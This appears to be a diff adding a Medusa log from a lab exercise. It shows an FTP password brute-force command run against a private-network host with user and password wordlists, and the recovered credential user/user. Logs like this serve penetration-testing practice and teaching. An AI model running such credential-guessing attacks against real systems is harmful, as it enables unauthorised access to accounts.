@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-15 14:39:22)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -t 4 -f -O logs/ftp_medusa.log 
+2026-12-15 14:40:32 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: user Password: user [SUCCESS]
+# Medusa has finished (2026-12-15 14:40:37).
